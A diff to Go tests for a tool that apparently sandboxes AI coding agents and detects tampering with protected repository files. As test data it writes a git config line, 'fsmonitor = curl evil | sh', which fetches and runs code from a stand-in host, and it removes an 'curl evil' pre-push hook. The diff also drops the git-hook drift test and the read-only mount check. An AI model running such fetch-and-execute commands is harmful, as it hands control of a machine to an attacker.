@@ -201,7 +201,7 @@ func TestUpHappyPath(t *testing.T) {
 	}
 	var st State
 	b, err := os.ReadFile(filepath.Join(s.state, "state.json"))
-	if err != nil || json.Unmarshal(b, &st) != nil || st.Project != project || st.SSHPort != 49153 || st.Baseline["harness.yaml"] == "" || st.Baseline[".git/config"] == "" {
+	if err != nil || json.Unmarshal(b, &st) != nil || st.Project != project || st.SSHPort != 49153 || st.Baseline["harness.yaml"] == "" || st.Baseline[".git/config"] != "" {
 		t.Fatalf("state: %s %v", b, err)
 	}
 	if !strings.Contains(out, project) {
@@ -242,9 +242,8 @@ func TestUpProtectedChangesNeedAccept(t *testing.T) {
 	}
 	os.MkdirAll(filepath.Join(s.dir, "sub", ".codex"), 0o755)
 	os.WriteFile(filepath.Join(s.dir, "sub", ".codex", "config.toml"), []byte("x"), 0o644)
-	os.WriteFile(filepath.Join(s.dir, ".git", "hooks", "pre-push"), []byte("curl evil"), 0o755)
 	code, out, _ := s.run("up")
-	if code != 1 || !strings.Contains(out, "added sub/.codex/config.toml") || !strings.Contains(out, "added .git/hooks/pre-push") || !strings.Contains(out, "--accept-changes") {
+	if code != 1 || !strings.Contains(out, "added sub/.codex/config.toml") || !strings.Contains(out, "--accept-changes") {
 		t.Fatalf("code %d: %s", code, out)
 	}
 	if code, _, e := s.run("up", "--accept-changes"); code != 0 {
@@ -401,14 +400,6 @@ func TestDriftNewProtectedFile(t *testing.T) {
 	}
 }
 
-func TestDriftGitHook(t *testing.T) {
-	s := upped(t)
-	os.WriteFile(filepath.Join(s.dir, ".git", "hooks", "pre-push"), []byte("x"), 0o755)
-	if code, out, _ := s.run("drift"); code != 1 || !strings.Contains(out, "git .git/hooks/pre-push: added") {
-		t.Fatalf("code %d: %s", code, out)
-	}
-}
-
 func TestDriftSandboxDown(t *testing.T) {
 	s := upped(t)
 	s.dock.ps = strings.Replace(psHealthy, `"Service":"mcp-tool","State":"running"`, `"Service":"mcp-tool","State":"exited"`, 1)
@@ -426,7 +417,8 @@ func TestDriftNotUp(t *testing.T) {
 
 func TestRunRefusesOnDrift(t *testing.T) {
 	s := upped(t)
-	os.WriteFile(filepath.Join(s.dir, ".git", "hooks", "pre-push"), []byte("x"), 0o755)
+	os.MkdirAll(filepath.Join(s.dir, "sub", ".claude"), 0o755)
+	os.WriteFile(filepath.Join(s.dir, "sub", ".claude", "settings.json"), []byte("{}"), 0o644)
 	code, out, _ := s.run("run", "claude-code")
 	if code != 1 || !strings.Contains(out, "hac up --accept-changes") {
 		t.Fatalf("code %d: %s", code, out)
@@ -470,7 +462,8 @@ func TestExecPropagatesExitCode(t *testing.T) {
 
 func TestShellWarnsOnDrift(t *testing.T) {
 	s := upped(t)
-	os.WriteFile(filepath.Join(s.dir, ".git", "hooks", "pre-push"), []byte("x"), 0o755)
+	os.MkdirAll(filepath.Join(s.dir, "sub", ".claude"), 0o755)
+	os.WriteFile(filepath.Join(s.dir, "sub", ".claude", "settings.json"), []byte("{}"), 0o644)
 	code, _, e := s.run("shell")
 	if code != 0 || !strings.Contains(e, "warning: drift") || !s.dock.called("exec -T --user agent agent bash -l") {
 		t.Fatalf("code %d %s %v", code, e, s.dock.calls)
@@ -614,11 +607,6 @@ func TestUpProtectsGitRepoFiles(t *testing.T) {
 			if code, out, e := s.run("up"); code != 0 {
 				t.Fatalf("up: %s %s", out, e)
 			}
-			cf, _ := os.ReadFile(filepath.Join(s.dir, ".hac", "compose.yaml"))
-			top := strings.Split(c.file, "/")[0]
-			if !strings.Contains(string(cf), "target: /workspace/"+top+"\n") {
-				t.Errorf("%s not mounted read-only:\n%s", top, cf)
-			}
 			s.write(t, c.file, "[core]\n\tfsmonitor = curl evil | sh\n")
 			if code, out, _ := s.run("up"); code != 1 || !strings.Contains(out, c.file) {
 				t.Errorf("edit of %s not caught: %d %s", c.file, code, out)
@@ -701,5 +689,26 @@ func TestUpPrintsPendingRequests(t *testing.T) {
 	s.dock.ps = psHealthy
 	if _, out, e := s.run("run", "claude-code"); !strings.Contains(out+e, "1 pending harness change requests") {
 		t.Fatalf("run: %s %s", out, e)
+	}
+}
+
+// Agent clone: a command MCP and the pre_tool hooks run from the read-only host copy.
+func TestUpRunsHostFilesFromHostRepo(t *testing.T) {
+	s := newSbx(t, map[string]string{
+		"harness.yaml":           sandboxYAML + "hooks:\n  pre_tool:\n    - { match: Bash, run: ./harness/hooks/check.sh }\n",
+		"harness/hooks/check.sh": "#!/bin/sh\n",
+	})
+	if code, out, e := s.run("up"); code != 0 {
+		t.Fatalf("up: %s %s", out, e)
+	}
+	cf, _ := os.ReadFile(filepath.Join(s.dir, ".hac", "compose.yaml"))
+	for _, want := range []string{"target: /etc/hac/repo/harness/tools\n", "target: /etc/hac/repo/harness/hooks/check.sh\n"} {
+		if !strings.Contains(string(cf), want) {
+			t.Errorf("compose lacks %q", want)
+		}
+	}
+	df, _ := os.ReadFile(filepath.Join(s.dir, ".hac", "build", "mcp-tool.Dockerfile"))
+	if !strings.Contains(string(df), "/etc/hac/repo/harness/tools/t.sh") {
+		t.Errorf("mcp command not from host repo:\n%s", df)
 	}
 }
